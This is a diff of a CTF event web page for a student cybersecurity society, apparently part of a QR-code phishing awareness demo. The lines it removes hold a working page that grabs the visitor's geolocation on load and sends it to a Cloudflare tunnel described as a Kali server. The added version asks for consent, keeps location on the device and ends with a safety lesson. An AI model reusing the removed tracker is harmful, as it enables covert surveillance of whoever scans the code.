@@ -1,193 +1,1147 @@
 <!DOCTYPE html>
 <html lang="en">
+
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Automated Location Check-In</title>
-    <style>
-        body {
-            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            min-height: 100vh;
-            margin: 0;
-            background-color: #e6f7ff; /* Light blue background for clean look */
-            color: #333;
-            text-align: center;
-        }
-        .container {
-            background: white;
-            padding: 50px;
-            border-radius: 15px;
-            box-shadow: 0 10px 30px rgba(0,0,0,0.15);
-            max-width: 700px;
-            width: 90%;
-            border-top: 8px solid #007bff;
-        }
-        h1 {
-            color: #007bff;
-            margin-bottom: 10px;
-        }
-        #status-message {
-            font-size: 1.2em;
-            padding: 20px;
-            border-radius: 10px;
-            margin-top: 20px;
-            transition: all 0.5s ease;
-            border: 2px solid #ccc;
-        }
-        .loading {
-            background-color: #fffbe6;
-            color: #856404;
-            border-color: #ffeeba;
-        }
-        .success {
-            background-color: #d4edda;
-            color: #155724;
-            border-color: #c3e6cb;
-        }
-        .error {
-            background-color: #f8d7da;
-            color: #721c24;
-            border-color: #f5c6cb;
-        }
-        #info-text {
-            margin-top: 30px;
-            padding: 15px;
-            background: #f9f9f9;
-            border-left: 5px solid #007bff;
-            font-style: italic;
-            color: #555;
-        }
-    </style>
+
+<meta charset="UTF-8">
+
+<meta name="viewport"
+content="width=device-width, initial-scale=1.0">
+
+<meta name="theme-color" content="#060b16">
+
+<meta name="referrer" content="no-referrer">
+
+<title>CTF Challenge | Cyber-Sec Society</title>
+
+<style>
+
+*{
+    margin:0;
+    padding:0;
+    box-sizing:border-box;
+}
+
+:root{
+    --background:#060b16;
+    --card:#101a30;
+    --border:#263d62;
+    --blue:#5285ff;
+    --green:#32d39a;
+    --text:#f0f5ff;
+    --muted:#a6b7d1;
+    --red:#ff6978;
+}
+
+body{
+    background:var(--background);
+    background-image:
+    radial-gradient(circle at 10% 15%,
+    #112452 0%,transparent 40%);
+    color:var(--text);
+    font-family:Arial,sans-serif;
+    min-height:100vh;
+}
+
+header{
+    background:#0c1528;
+    border-bottom:1px solid var(--border);
+    padding:22px 6%;
+}
+
+.nav{
+    max-width:1200px;
+    margin:auto;
+    display:flex;
+    justify-content:space-between;
+    align-items:center;
+    gap:15px;
+}
+
+.logo{
+    font-weight:900;
+    font-size:22px;
+    letter-spacing:1px;
+}
+
+.blue{
+    color:var(--blue);
+}
+
+.green{
+    color:var(--green);
+}
+
+.nav-tag{
+    color:var(--muted);
+    font-size:13px;
+}
+
+main{
+    max-width:1150px;
+    margin:65px auto;
+    padding:0 22px;
+    display:grid;
+    grid-template-columns:1fr 1fr;
+    gap:40px;
+    align-items:start;
+}
+
+.eyebrow{
+    display:inline-block;
+    color:#8babff;
+    background:#11234b;
+    border:1px solid #254689;
+    padding:9px 15px;
+    border-radius:30px;
+    font-size:11px;
+    letter-spacing:2px;
+    font-weight:bold;
+    margin-bottom:24px;
+}
+
+h1{
+    font-size:clamp(38px,5vw,65px);
+    line-height:1.08;
+    margin-bottom:22px;
+    letter-spacing:-1.5px;
+}
+
+h2{
+    font-size:25px;
+    margin-bottom:15px;
+}
+
+h3{
+    font-size:17px;
+    margin-bottom:10px;
+}
+
+p{
+    color:var(--muted);
+    line-height:1.8;
+    font-size:15px;
+    margin:12px 0;
+}
+
+.features{
+    display:grid;
+    gap:14px;
+    margin-top:30px;
+}
+
+.feature{
+    display:flex;
+    align-items:center;
+    gap:18px;
+    background:var(--card);
+    border:1px solid var(--border);
+    padding:17px;
+    border-radius:12px;
+    transition:0.2s;
+}
+
+.feature:hover{
+    border-color:var(--blue);
+    transform:translateY(-2px);
+}
+
+.number{
+    background:#172d59;
+    color:#84a7ff;
+    border-radius:10px;
+    padding:15px;
+    font-size:18px;
+    font-weight:bold;
+}
+
+.feature p{
+    margin:5px 0 0;
+    font-size:13px;
+}
+
+.feature strong{
+    font-size:15px;
+}
+
+.card{
+    background:var(--card);
+    border:1px solid var(--border);
+    padding:28px;
+    border-radius:17px;
+    margin-bottom:22px;
+    box-shadow:0 15px 45px #0004;
+}
+
+.card-header{
+    display:flex;
+    justify-content:space-between;
+    align-items:center;
+    flex-wrap:wrap;
+    gap:10px;
+    margin-bottom:18px;
+}
+
+.badge{
+    color:#83a9ff;
+    background:#18315c;
+    font-size:11px;
+    font-weight:bold;
+    letter-spacing:1px;
+    padding:8px 13px;
+    border-radius:25px;
+}
+
+button{
+    width:100%;
+    padding:15px;
+    border:none;
+    border-radius:9px;
+    background:#315ce5;
+    color:white;
+    font-weight:bold;
+    font-size:15px;
+    cursor:pointer;
+    margin-top:13px;
+    transition:0.2s;
+}
+
+button:hover{
+    background:#2448d8;
+    transform:translateY(-2px);
+}
+
+button:disabled{
+    opacity:0.5;
+    cursor:not-allowed;
+    transform:none;
+}
+
+button:focus-visible{
+    outline:3px solid #8babff;
+    outline-offset:3px;
+}
+
+.secondary{
+    background:#243756;
+    border:1px solid #344d75;
+}
+
+.secondary:hover{
+    background:#30476e;
+}
+
+.notice{
+    background:#0a1325;
+    border-left:4px solid var(--blue);
+    padding:17px;
+    border-radius:8px;
+    margin:20px 0;
+}
+
+.notice p{
+    font-size:13px;
+    margin-bottom:0;
+}
+
+.notice strong{
+    font-size:14px;
+}
+
+.status{
+    background:#0a1325;
+    padding:15px;
+    border-radius:8px;
+    font-size:13px;
+    color:var(--muted);
+    margin-top:18px;
+    line-height:1.7;
+    overflow-wrap:anywhere;
+}
+
+.success{
+    color:#43e5ad;
+    background:#10362d;
+    border:1px solid #236c54;
+}
+
+.error{
+    color:#ff99a5;
+    background:#351b28;
+    border:1px solid #793345;
+}
+
+.loading{
+    color:#ffda82;
+    background:#332b18;
+    border:1px solid #695329;
+}
+
+.result-box{
+    background:#080f20;
+    border:1px solid var(--border);
+    border-radius:12px;
+    padding:20px;
+    margin-top:18px;
+}
+
+.result-row{
+    display:flex;
+    justify-content:space-between;
+    gap:12px;
+    padding:15px 0;
+    border-bottom:1px solid #263957;
+}
+
+.result-row:last-child{
+    border-bottom:none;
+}
+
+.result-row span{
+    color:var(--muted);
+    font-size:14px;
+}
+
+.result-row strong{
+    color:var(--green);
+    font-size:14px;
+    overflow-wrap:anywhere;
+    text-align:right;
+}
+
+.awareness{
+    background:#301b25;
+    border:1px solid #823543;
+    padding:24px;
+    border-radius:14px;
+    margin-top:20px;
+}
+
+.awareness h2{
+    color:#ff8293;
+}
+
+.awareness p{
+    color:#eac2cb;
+    font-size:14px;
+}
+
+.awareness li{
+    margin-left:20px;
+    line-height:1.9;
+    color:#eac2cb;
+    font-size:14px;
+}
+
+footer{
+    border-top:1px solid var(--border);
+    padding:27px;
+    text-align:center;
+    font-size:13px;
+    color:#8498ba;
+    line-height:1.9;
+}
+
+[hidden]{
+    display:none !important;
+}
+
+@media(max-width:780px){
+
+    main{
+        grid-template-columns:1fr;
+        margin:32px auto;
+        gap:25px;
+    }
+
+    header{
+        padding:19px 5%;
+    }
+
+    .nav-tag{
+        display:none;
+    }
+
+    .logo{
+        font-size:19px;
+    }
+
+    .card{
+        padding:21px;
+    }
+
+    .feature{
+        padding:15px;
+    }
+
+    h2{
+        font-size:22px;
+    }
+}
+
+</style>
+
 </head>
+
 <body>
 
-    <div class="container">
-        <h1>Welcome to the Location Tracker Page</h1>
+<header>
 
-        <p>This page automatically finds your location and transmits it to our central monitoring system.</p>
+<div class="nav">
 
-        <div id="status-message" class="loading">
-            Initializing location service...
-        </div>
+<div class="logo">
+<span class="blue">CYBER-SEC</span> SOCIETY
+</div>
 
-        <div id="info-text">
-            If location tracking fails, the system will display an error, but the tracking attempt is logged.
-        </div>
-    </div>
+<div class="nav-tag">
+PAF-IAST | Cybersecurity Community
+</div>
 
-    <script>
-        // ===============================================================
-        // !!! CRITICAL: UPDATE THIS URL !!!
-        // Use the external URL provided by your Cloudflare Tunnel (e.g., yourdomain.com/checkin)
-        // ===============================================================
-        const CHECK_IN_API_URL = "https://anonymous-mixer-businesses-grad.trycloudflare.com"; 
+</div>
 
-        const statusMessage = document.getElementById('status-message');
-        const infoText = document.getElementById('info-text');
+</header>
 
-        /**
-         * Updates the status box dynamically.
-         * @param {string} message The text to display.
-         * @param {string} type 'loading', 'success', or 'error'.
-         */
-        function updateStatus(message, type) {
-            statusMessage.textContent = message;
-            statusMessage.className = '';
-            statusMessage.classList.add(type);
+<main>
+
+<!-- LEFT SECTION -->
+
+<section>
+
+<div class="eyebrow">
+CAPTURE THE FLAG COMPETITION
+</div>
+
+<h1>
+Think. Hack.
+<br>
+<span class="blue">Capture the Flag.</span>
+</h1>
+
+<p>
+Explore cybersecurity challenges, demonstrate
+your technical abilities and discover the
+importance of digital security through
+practical learning.
+</p>
+
+<div class="features">
+
+<div class="feature">
+
+<div class="number">01</div>
+
+<div>
+<strong>Web Security</strong>
+<p>Explore application security concepts.</p>
+</div>
+
+</div>
+
+<div class="feature">
+
+<div class="number">02</div>
+
+<div>
+<strong>Digital Forensics</strong>
+<p>Investigate evidence and discover hidden clues.</p>
+</div>
+
+</div>
+
+<div class="feature">
+
+<div class="number">03</div>
+
+<div>
+<strong>Cryptography</strong>
+<p>Understand secure communication and encryption.</p>
+</div>
+
+</div>
+
+<div class="feature">
+
+<div class="number">04</div>
+
+<div>
+<strong>Cybersecurity Awareness</strong>
+<p>Recognize online threats and privacy risks.</p>
+</div>
+
+</div>
+
+</div>
+
+</section>
+
+<!-- RIGHT SECTION -->
+
+<section>
+
+<!-- PARTICIPANT CHECK-IN -->
+
+<div class="card">
+
+<div class="card-header">
+
+<span class="badge">
+PARTICIPANT PORTAL
+</span>
+
+</div>
+
+<h2>Event Check-in</h2>
+
+<p>
+Welcome to the Cyber-Sec Society CTF event.
+Confirm your participation using the button below.
+</p>
+
+<div class="notice">
+
+<strong>Participant Consent</strong>
+
+<p>
+Selecting Agree and Check In sends a participation
+confirmation to the organizer's live dashboard.
+The application stores the confirmation and its
+timestamp.
+</p>
+
+<p>
+Your GPS coordinates are not submitted.
+Hosting providers may process network information.
+</p>
+
+</div>
+
+<button id="checkinButton">
+Agree and Check In →
+</button>
+
+<button id="declineButton" class="secondary">
+Continue Without Checking In
+</button>
+
+<div class="status"
+     id="checkinStatus"
+     role="status"
+     aria-live="polite">
+
+Waiting for your choice.
+
+</div>
+
+<button id="anotherButton"
+        class="secondary"
+        hidden>
+
+Start Another Check-in
+
+</button>
+
+</div>
+
+<!-- LOCATION SECTION -->
+
+<div class="card">
+
+<div class="card-header">
+
+<span class="badge">
+DEVICE PRIVACY LAB
+</span>
+
+</div>
+
+<h2>Location Scanner</h2>
+
+<p>
+Discover how accurately your browser can
+determine your current geographic location.
+</p>
+
+<div class="notice">
+
+<strong>Optional Location Permission</strong>
+
+<p>
+Your browser may ask for permission to access
+your location. The results are displayed only
+on your device.
+</p>
+
+</div>
+
+<button id="locationButton">
+Show My Location
+</button>
+
+<div class="status"
+     id="locationStatus"
+     role="status"
+     aria-live="polite">
+
+Location has not been requested.
+
+</div>
+
+<div class="result-box" id="results" hidden>
+
+<h3 class="blue">Detected Location Details</h3>
+
+<div class="result-row">
+
+<span>Latitude</span>
+<strong id="latitude">—</strong>
+
+</div>
+
+<div class="result-row">
+
+<span>Longitude</span>
+<strong id="longitude">—</strong>
+
+</div>
+
+<div class="result-row">
+
+<span>Accuracy</span>
+<strong id="accuracy">—</strong>
+
+</div>
+
+<div class="result-row">
+
+<span>Location Time</span>
+<strong id="locationTime">—</strong>
+
+</div>
+
+</div>
+
+<button id="clearButton"
+        class="secondary"
+        hidden>
+
+Clear Location
+
+</button>
+
+</div>
+
+<!-- AWARENESS SECTION -->
+
+<div class="card">
+
+<h2>Security Challenge</h2>
+
+<p>
+Did you verify the destination of the QR code
+before opening this website?
+</p>
+
+<button id="revealButton">
+Reveal Security Lesson
+</button>
+
+<div class="awareness" id="awareness" hidden>
+
+<h2>THINK BEFORE YOU SCAN!</h2>
+
+<p>
+You have participated in a cybersecurity
+awareness demonstration.
+</p>
+
+<p>
+A professional-looking website and a familiar
+organization name do not guarantee that a
+website is trustworthy.
+</p>
+
+<h3>Protect Yourself</h3>
+
+<ul>
+
+<li>Check the QR code destination.</li>
+
+<li>Verify the website domain.</li>
+
+<li>Review unexpected permission requests.</li>
+
+<li>Never enter passwords on suspicious websites.</li>
+
+<li>Avoid sharing unnecessary personal information.</li>
+
+<li>Report suspicious QR codes.</li>
+
+</ul>
+
+<p>
+<strong>
+Stay Alert. Stay Secure.
+</strong>
+</p>
+
+</div>
+
+</div>
+
+</section>
+
+</main>
+
+<footer>
+
+Cyber-Sec Society | PAF-IAST
+
+<br>
+
+QR-Trace — Educational Cybersecurity Demonstration
+
+<br>
+
+Learn. Practice. Defend.
+
+</footer>
+
+<script>
+
+// ==========================================
+// CLOUDFLARE BACKEND CONFIGURATION
+// ==========================================
+
+const API_BASE =
+"https://anonymous-mixer-businesses-grad.trycloudflare.com";
+
+
+// ==========================================
+// ELEMENT REFERENCES
+// ==========================================
+
+const el = id => document.getElementById(id);
+
+let checkinBusy = false;
+
+let checkinCompleted = false;
+
+let locationVersion = 0;
+
+
+// ==========================================
+// STATUS MESSAGE FUNCTION
+// ==========================================
+
+function updateStatus(id, message, type = "") {
+
+    const element = el(id);
+
+    element.textContent = message;
+
+    element.className = "status";
+
+    if(type){
+        element.classList.add(type);
+    }
+}
+
+
+// ==========================================
+// SEND PARTICIPANT CHECK-IN TO KALI
+// ==========================================
+
+el("checkinButton").addEventListener(
+    "click",
+    async function(){
+
+        if(checkinBusy || checkinCompleted){
+            return;
         }
 
-        /**
-         * Sends the gathered location data to your Kali API.
-         * @param {number} lat Latitude.
-         * @param {number} lon Longitude.
-         * @param {number} acc Accuracy radius.
-         */
-        async function sendDataToAPI(lat, lon, acc) {
-            updateStatus("Location secured. Transmitting data to Kali Server...", "loading");
+        checkinBusy = true;
 
-            const payload = {
-                latitude: lat,
-                longitude: lon,
-                accuracy: acc,
-                // Include metadata to identify the source/page if needed
-                source: "GitHubPagesScan" 
-            };
+        el("checkinButton").disabled = true;
 
-            try {
-                const response = await fetch(CHECK_IN_API_URL, {
-                    method: 'POST',
-                    headers: {
-                        'Content-Type': 'application/json',
+        el("declineButton").disabled = true;
+
+        updateStatus(
+            "checkinStatus",
+            "Connecting to the event dashboard...",
+            "loading"
+        );
+
+        const controller = new AbortController();
+
+        const timeout = setTimeout(function(){
+
+            controller.abort();
+
+        },15000);
+
+        try{
+
+            const response = await fetch(
+                API_BASE + "/api/checkin",
+                {
+                    method:"POST",
+
+                    mode:"cors",
+
+                    credentials:"omit",
+
+                    redirect:"error",
+
+                    signal:controller.signal,
+
+                    headers:{
+                        "Content-Type":"application/json"
                     },
-                    body: JSON.stringify(payload),
-                });
 
-                const responseData = await response.json();
+                    body:JSON.stringify({
+                        consent:true,
+                        event:"checkin"
+                    })
+                }
+            );
 
-                if (response.ok) {
-                    updateStatus(`✅ SUCCESS: Location recorded and sent to system.`, "success");
-                    infoText.innerHTML = `<strong>System Confirmed:</strong> ${responseData.message || 'Event successfully logged.'}`;
-                } else {
-                    const serverError = responseData.error || 'Unknown Server Error';
-                    updateStatus(`❌ API FAILURE: Server responded with status ${response.status}. Details: ${serverError}`, "error");
-                    infoText.innerHTML = `<strong>Tracking Warning:</strong> Server failed to accept location data.`;
+            if(!response.ok){
+
+                throw new Error(
+                    "Backend returned HTTP " +
+                    response.status
+                );
+            }
+
+            const data = await response.json();
+
+            if(data.success !== true){
+
+                throw new Error(
+                    "Unable to confirm participation."
+                );
+            }
+
+            checkinCompleted = true;
+
+            updateStatus(
+                "checkinStatus",
+                "✓ Successfully checked in! Your participation has been recorded.",
+                "success"
+            );
+
+            el("checkinButton").textContent =
+                "✓ Checked In";
+
+            el("anotherButton").hidden = false;
+
+        }catch(error){
+
+            let message;
+
+            if(error.name === "AbortError"){
+
+                message =
+                    "Connection timed out. Your check-in could not be confirmed.";
+
+            }else{
+
+                message =
+                    "Unable to confirm check-in. " +
+                    error.message;
+            }
+
+            updateStatus(
+                "checkinStatus",
+                message,
+                "error"
+            );
+
+            el("checkinButton").disabled = false;
+
+            el("declineButton").disabled = false;
+
+            el("checkinButton").textContent =
+                "Try Again";
+
+        }finally{
+
+            clearTimeout(timeout);
+
+            checkinBusy = false;
+        }
+    }
+);
+
+
+// ==========================================
+// DECLINE CHECK-IN
+// ==========================================
+
+el("declineButton").addEventListener(
+    "click",
+    function(){
+
+        if(checkinBusy){
+            return;
+        }
+
+        checkinCompleted = true;
+
+        el("checkinButton").disabled = true;
+
+        el("declineButton").disabled = true;
+
+        el("anotherButton").hidden = false;
+
+        updateStatus(
+            "checkinStatus",
+            "Check-in skipped. You may continue exploring the page.",
+            ""
+        );
+    }
+);
+
+
+// ==========================================
+// ALLOW REPEATED CHECK-INS
+// ==========================================
+
+el("anotherButton").addEventListener(
+    "click",
+    function(){
+
+        checkinCompleted = false;
+
+        el("checkinButton").disabled = false;
+
+        el("declineButton").disabled = false;
+
+        el("checkinButton").textContent =
+            "Agree and Check In →";
+
+        el("anotherButton").hidden = true;
+
+        updateStatus(
+            "checkinStatus",
+            "Ready for another check-in."
+        );
+    }
+);
+
+
+// ==========================================
+// LOCAL DEVICE LOCATION
+// ==========================================
+
+el("locationButton").addEventListener(
+    "click",
+    function(){
+
+        if(!window.isSecureContext){
+
+            updateStatus(
+                "locationStatus",
+                "A secure HTTPS connection is required.",
+                "error"
+            );
+
+            return;
+        }
+
+        if(!navigator.geolocation){
+
+            updateStatus(
+                "locationStatus",
+                "Your browser does not support location services.",
+                "error"
+            );
+
+            return;
+        }
+
+        const version = ++locationVersion;
+
+        el("locationButton").disabled = true;
+
+        el("results").hidden = true;
+
+        el("clearButton").hidden = false;
+
+        updateStatus(
+            "locationStatus",
+            "Requesting location permission...",
+            "loading"
+        );
+
+        navigator.geolocation.getCurrentPosition(
+
+            function(position){
+
+                if(version !== locationVersion){
+                    return;
                 }
 
-            } catch (error) {
-                console.error("API Connection Error:", error);
-                updateStatus(`🔥 CONNECTION ERROR: Could not reach ${CHECK_IN_API_URL}. Check your tunnel/network.`, "error");
-                infoText.innerHTML = `<strong>Tracking Failure:</strong> Network connectivity issue detected.`;
-            }
-        }
+                const latitude =
+                    position.coords.latitude;
 
-        /**
-         * Main function: Gets location and then triggers the API send.
-         */
-        function getLocationAndProcess() {
-            if ("geolocation" in navigator) {
-                updateStatus("⏳ Requesting location permission...", "loading");
+                const longitude =
+                    position.coords.longitude;
 
-                navigator.geolocation.getCurrentPosition(
-                    (position) => {
-                        const lat = position.coords.latitude;
-                        const lon = position.coords.longitude;
-                        const accuracy = position.coords.accuracy;
+                const accuracy =
+                    position.coords.accuracy;
 
-                        // Update visible UI elements first
-                        document.querySelector('.container h1').textContent = "Location Found!";
-                        updateStatus(`🌐 Location captured: Lat ${lat.toFixed(4)}, Lon ${lon.toFixed(4)}. Sending data...`, "loading");
+                el("latitude").textContent =
+                    latitude.toFixed(6) + "°";
 
-                        // Immediately send data to the backend
-                        sendDataToAPI(lat, lon, accuracy);
-                    },
-                    (error) => {
-                        let errorMessage = "Unknown error.";
-                        switch(error.code) {
-                            case error.PERMISSION_DENIED:
-                                errorMessage = "❌ Location Blocked: User denied location access.";
-                                break;
-                            case error.POSITION_UNAVAILABLE:
-                                errorMessage = "❌ Location Unreliable: GPS signal lost.";
-                                break;
-                            case error.TIMEOUT:
-                                errorMessage = "❌ Time Out: Location fix took too long.";
-                                break;
-                        }
-                        updateStatus(`🚨 FATAL ERROR: ${errorMessage}`, "error");
-                        infoText.innerHTML = `<strong>Fallback:</strong> Location could not be determined automatically.`;
-                    }
+                el("longitude").textContent =
+                    longitude.toFixed(6) + "°";
+
+                el("accuracy").textContent =
+                    "±" +
+                    Math.round(accuracy) +
+                    " metres";
+
+                el("locationTime").textContent =
+                    new Date(
+                        position.timestamp
+                    ).toLocaleTimeString();
+
+                el("results").hidden = false;
+
+                el("locationButton").disabled = false;
+
+                el("locationButton").textContent =
+                    "Refresh My Location";
+
+                updateStatus(
+                    "locationStatus",
+                    "✓ Location detected and displayed locally.",
+                    "success"
                 );
-            } else {
-                updateStatus("⚠️ Browser Unsupported: Geolocation API not available on this device.", "error");
-                infoText.innerHTML = `<strong>Fallback:</strong> Cannot use GPS. Manual entry needed (if implemented).`;
-            }
-        }
+            },
 
-        // Execute the logic immediately upon page load
-        getLocationAndProcess();
-    </script>
+            function(error){
+
+                if(version !== locationVersion){
+                    return;
+                }
+
+                let message;
+
+                switch(error.code){
+
+                    case 1:
+
+                        message =
+                            "Location permission denied.";
+
+                        break;
+
+                    case 2:
+
+                        message =
+                            "Your location is currently unavailable.";
+
+                        break;
+
+                    case 3:
+
+                        message =
+                            "Location request timed out.";
+
+                        break;
+
+                    default:
+
+                        message =
+                            "Unable to determine your location.";
+                }
+
+                updateStatus(
+                    "locationStatus",
+                    message,
+                    "error"
+                );
+
+                el("locationButton").disabled = false;
+
+                el("clearButton").hidden = false;
+
+            },
+
+            {
+                enableHighAccuracy:true,
+                timeout:15000,
+                maximumAge:0
+            }
+        );
+    }
+);
+
+
+// ==========================================
+// CLEAR LOCATION INFORMATION
+// ==========================================
+
+function clearLocation(){
+
+    locationVersion++;
+
+    el("latitude").textContent = "—";
+
+    el("longitude").textContent = "—";
+
+    el("accuracy").textContent = "—";
+
+    el("locationTime").textContent = "—";
+
+    el("results").hidden = true;
+
+    el("clearButton").hidden = true;
+
+    el("locationButton").disabled = false;
+
+    el("locationButton").textContent =
+        "Show My Location";
+
+    updateStatus(
+        "locationStatus",
+        "Location information cleared."
+    );
+}
+
+el("clearButton").addEventListener(
+    "click",
+    clearLocation
+);
+
+window.addEventListener(
+    "pagehide",
+    clearLocation
+);
+
+
+// ==========================================
+// CYBERSECURITY AWARENESS REVEAL
+// ==========================================
+
+el("revealButton").addEventListener(
+    "click",
+    function(){
+
+        el("awareness").hidden = false;
+
+        el("revealButton").hidden = true;
+
+        el("awareness").scrollIntoView({
+            behavior:"smooth",
+            block:"start"
+        });
+    }
+);
+
+</script>
+
 </body>
 </html>
